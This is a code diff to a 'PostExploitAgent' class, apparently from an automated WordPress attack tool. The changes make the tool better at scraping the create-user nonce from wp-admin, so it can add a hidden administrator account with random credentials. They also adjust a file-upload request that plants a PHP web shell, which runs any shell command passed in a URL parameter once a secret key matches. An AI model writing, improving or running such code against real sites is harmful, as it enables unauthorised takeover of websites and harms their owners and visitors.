@@ -39,14 +39,16 @@ class PostExploitAgent(Agent):
         try:
             r = http.request(base + "/wp-admin/user-new.php", timeout=15)
             if not r or r.status_code != 200: return
-            m = re.search(r'name="_wpnonce"[^>]*value="([^"]+)"', r.text or "")
+            m = re.search(r'name="_wpnonce_create-user"[^>]*value="([^"]+)"', r.text or "")
+            if not m: m = re.search(r'value="([^"]+)"[^>]*name="_wpnonce_create-user"', r.text or "")
+            if not m: m = re.search(r'name="_wpnonce"[^>]*value="([^"]+)"', r.text or "")
             if not m: m = re.search(r'value="([^"]+)"[^>]*name="_wpnonce"', r.text or "")
             if not m: return
             nonce = m.group(1)
             u = "dwp_" + _rand(5)
             pw = "Dwp!" + _rand(8) + "9"
             em = u + "@example.com"
-            data = {"_wpnonce": nonce, "_wp_http_referer": "/wp-admin/user-new.php",
+            data = {"_wpnonce_create-user": nonce, "_wp_http_referer": "/wp-admin/user-new.php", "pw_weak": "on",
                     "action": "createuser", "user_login": u, "email": em,
                     "pass1": pw, "pass2": pw, "role": "administrator",
                     "createuser": "Add New User"}
@@ -72,7 +74,7 @@ class PostExploitAgent(Agent):
             key = _rand(8)
             fn = "dwp_" + _rand(6) + ".php"
             php = "<?php if(isset($_GET['k'])&&$_GET['k']==='%s'){echo 'DWP_OK';system($_GET['c']);} ?>" % key
-            rr = http.request(url, "POST", data={"cmd": "upload", "target": "l1_Lw"},
+            rr = http.request(url, "POST", data={"cmd": "upload", "target": "l1_Lw", "reqid": str(random.randint(1000000000, 9999999999)), "mtime[]": str(random.randint(1700000000, 1760000000))},
                               files={"upload[]": (fn, php, "application/x-php")},
                               timeout=25, allow_redirects=False)
             if not rr or not rr.text: return
